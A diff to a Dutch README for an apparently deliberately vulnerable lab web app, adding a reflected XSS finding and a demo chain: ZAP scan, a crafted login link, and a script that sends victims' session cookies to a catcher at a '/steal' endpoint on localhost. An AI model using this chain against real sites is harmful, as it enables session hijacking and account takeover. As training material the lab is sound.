@@ -22,6 +22,7 @@ inloggende gebruiker buitmaakt en daarmee diens account overneemt.
 
 | # | Kwetsbaarheid | Locatie | OWASP / CWE |
 |---|---------------|---------|-------------|
+| 0 | **Reflected XSS** — de `msg`-parameter op de loginpagina wordt ongeëscaped teruggegeven (door ZAP gevonden) | `app.py` (`/`) + `index.html` | A03 / CWE-79 |
 | 1a | **Stored XSS (banner)** — `/announcement` slaat een site-brede mededeling onbewerkt op en rendert die met `\| safe` op de **login- én dashboardpagina** | `app.py` (`/announcement`) + `index.html`/`dashboard.html` | A03 / CWE-79 |
 | 1b | **Stored XSS (notes)** — `/notes` slaat invoer onbewerkt op en rendert met `\| safe` | `app.py` (`/notes`) + `templates/notes.html` | A03 / CWE-79 |
 | 2 | **Session-cookie zonder HttpOnly** — leesbaar via `document.cookie` | `app.py` (`SESSION_COOKIE_HTTPONLY = False`) | A05 / CWE-1004 |
@@ -74,24 +75,43 @@ slachtoffer, vangt de cookie op en bewijst de overname. Voorbeeld:
 
 ---
 
+## De volledige keten: scan → vind XSS → capture bij login
+
+1. **Scan** met OWASP ZAP (zie `red-team/scanning/README.md`). Het rapport toont
+   **Cross Site Scripting (Reflected)** op de `msg`-parameter van de loginpagina.
+   *(SQL Injection staat op PASS — die is verholpen.)*
+2. **Gebruik** die XSS: `live_capture.py --vector reflected` maakt een geprepareerde
+   login-link met de payload.
+3. **Capture**: zodra het slachtoffer via die link inlogt, stuurt de payload de
+   session-cookie naar de catcher en neemt de aanvaller de sessie over.
+
 ## Live demo — script wacht op een echte login (aanbevolen voor de video)
 
-`live_capture.py` plant de payload, start de catcher en **wacht** tot een echt
-slachtoffer inlogt en /notes opent. Zodra de cookie binnenkomt, neemt de
-aanvaller de sessie automatisch over.
+`live_capture.py` start de catcher en **wacht** tot een echt slachtoffer inlogt.
+Zodra de cookie binnenkomt, neemt de aanvaller de sessie automatisch over.
 
 ```bash
 cd red-team/tools
-# Banner-vector (standaard): cookie wordt opgevangen zodra het slachtoffer inlogt
+
+# Reflected-vector (standaard, = de door ZAP gevonden XSS): geprepareerde login-link
+python live_capture.py --url http://localhost:8080 --vector reflected
+
+# Banner-vector: stored XSS in de mededeling; vuurt op login + dashboard
 python live_capture.py --url http://localhost:8080 --vector banner
 
-# Notes-vector: cookie wordt opgevangen wanneer het slachtoffer /notes opent
+# Notes-vector: stored XSS; vuurt wanneer het slachtoffer /notes opent
 python live_capture.py --url http://localhost:8080 --vector notes
 ```
 
-Met `--vector banner` plant het script de payload in de site-brede
-mededeling-banner. Open de app daarna in een (incognito-)venster en **log in** —
-zodra het dashboard laadt, vuurt de payload en wordt de cookie opgevangen.
+**Reflected (de scan-bevinding):** het script print een link als
+`http://localhost:8080/?msg=<payload>`. Stuur die naar het slachtoffer; wanneer
+het in dat venster **inlogt**, onderschept de payload het inloggen, stuurt de
+session-cookie naar de catcher (alleen de cookie, niet het wachtwoord) en de
+aanvaller is binnen.
+
+**Banner (stored):** plant de payload in de mededeling-banner; open daarna de app
+in een (incognito-)venster en **log in** — zodra het dashboard laadt, wordt de
+cookie opgevangen.
 
 ```
 [1] Catcher luistert op 0.0.0.0:9000 (payload-doel: http://localhost:9000/steal)
